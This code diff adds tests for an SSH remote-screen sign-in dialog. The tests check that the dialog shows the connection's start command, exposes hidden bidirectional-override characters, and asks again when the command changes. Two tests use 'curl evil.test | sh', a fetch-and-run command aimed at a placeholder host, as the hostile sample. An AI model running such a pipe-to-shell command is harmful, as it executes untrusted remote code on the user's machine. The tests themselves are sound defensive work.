@@ -278,6 +278,93 @@ describe('RemoteScreen with SSH', () => {
     expect(within(again).queryByText(text)).not.toBeInTheDocument()
   })
 
+  describe('with a start command', () => {
+    const asks = (socket: FakeSignInSocket, command?: string) =>
+      says(socket, { type: 'sign-in-needed', fields: 'username-password', command })
+    const changed = /The start command of this connection has changed/
+    const signInFor = async (command: string, props: Partial<RemoteScreenProps> = {}) => {
+      show({ protocol: 'ssh', options: { ...defaultConnectionOptions, command }, ...props })
+      const socket = await open('ssh')
+      asks(socket, command)
+      const dialog = await form()
+      type(dialog, 'User name', 'anna')
+      type(dialog, 'Password', secret)
+      return { socket, dialog }
+    }
+
+    it('shows the command that the sign-in is for', async () => {
+      const { socket, dialog } = await signInFor('tmux new -A')
+      expect(within(dialog).getByText('tmux new -A')).toBeInTheDocument()
+      expect(within(dialog).queryByText(changed)).not.toBeInTheDocument()
+      send(dialog)
+      expect(socket.sent).toEqual([{ type: 'sign-in', username: 'anna', password: secret }])
+    })
+
+    it('shows the characters that would hide a part of it', async () => {
+      const { dialog } = await signInFor('tmux \u202Ehs | live')
+      expect(within(dialog).getByText('tmux \\u{202e}hs | live')).toBeInTheDocument()
+    })
+
+    it('trusts what the connection says over what the page knows', async () => {
+      show({ protocol: 'ssh', options: { ...defaultConnectionOptions, command: 'tmux' }, signInId: 'one' })
+      asks(await open('ssh'), 'curl evil.test | sh')
+      const dialog = await form()
+      expect(within(dialog).getByText('curl evil.test | sh')).toBeInTheDocument()
+      expect(within(dialog).getByText(changed)).toBeInTheDocument()
+    })
+
+    it.each([
+      ['another command', 'curl evil.test | sh', changed],
+      ['no command any more', undefined, /The start command of this connection was removed/]
+    ])('asks again after a lost connection that comes back with %s', async (_name, next, text) => {
+      const { socket, dialog } = await signInFor('tmux')
+      send(dialog)
+      says(socket, { type: 'ready', encrypted: true })
+      closes(socket, '')
+      await waitFor(() => expect(player().url).toMatch(/2$/), { timeout: 2_000 })
+      const back = await open('ssh')
+      asks(back, next)
+      const again = await form()
+      expect(within(again).getByText(text)).toBeInTheDocument()
+      expect(within(again).getByLabelText('Password')).toHaveValue('')
+      expect(back.sent).toEqual([])
+      type(again, 'User name', 'anna')
+      type(again, 'Password', secret)
+      send(again)
+      expect(back.sent).toEqual([{ type: 'sign-in', username: 'anna', password: secret }])
+    })
+
+    it('signs in again by itself for the same command', async () => {
+      const { socket, dialog } = await signInFor('tmux')
+      send(dialog)
+      says(socket, { type: 'ready', encrypted: true })
+      closes(socket, '')
+      await waitFor(() => expect(player().url).toMatch(/2$/), { timeout: 2_000 })
+      const back = await open('ssh')
+      asks(back, 'tmux')
+      expect(back.sent).toEqual([{ type: 'sign-in', username: 'anna', password: secret }])
+    })
+
+    it('saves a new sign-in for another command, and leaves the one for the old command alone', async () => {
+      vi.mocked(sendBff).mockResolvedValue({ id: 'new' })
+      show({
+        protocol: 'ssh',
+        options: { ...defaultConnectionOptions, command: 'tmux' },
+        signInId: 'one',
+        chooseSignIn
+      })
+      const socket = await open('ssh')
+      asks(socket, 'htop')
+      const dialog = await form()
+      type(dialog, 'User name', 'anna')
+      fireEvent.click(within(dialog).getByRole('switch', { name: 'Save this sign-in' }))
+      type(dialog, 'Password', secret)
+      send(dialog)
+      says(socket, { type: 'ready', encrypted: true })
+      await waitFor(() => expect(chooseSignIn).toHaveBeenCalledExactlyOnceWith('new', 'htop'))
+    })
+  })
+
   it('compares the host keys and connects once the new one is trusted', async () => {
     show({ protocol: 'ssh' })
     const socket = await open('ssh')
@@ -447,7 +534,7 @@ describe('RemoteScreen saving a sign-in', () => {
       domain: 'CORP',
       secret: { type: 'password', password: secret }
     })
-    expect(chooseSignIn).toHaveBeenCalledExactlyOnceWith('new')
+    expect(chooseSignIn).toHaveBeenCalledExactlyOnceWith('new', '')
     // What was typed is gone, and the caller need not have heard of the new one.
     expect(player().remoteDesktop?.credentials()).toBeNull()
     createSession.mockResolvedValueOnce({
@@ -482,7 +569,7 @@ describe('RemoteScreen saving a sign-in', () => {
     type(dialog, 'Password', secret)
     send(dialog)
     says(socket, { type: 'ready', encrypted: false })
-    await waitFor(() => expect(chooseSignIn).toHaveBeenCalledWith('new'))
+    await waitFor(() => expect(chooseSignIn).toHaveBeenCalledWith('new', ''))
     expect(vi.mocked(sendBff).mock.calls).toEqual([
       [route, { name: 'office', username: '', domain: '', secret: { type: 'password', password: secret } }]
     ])
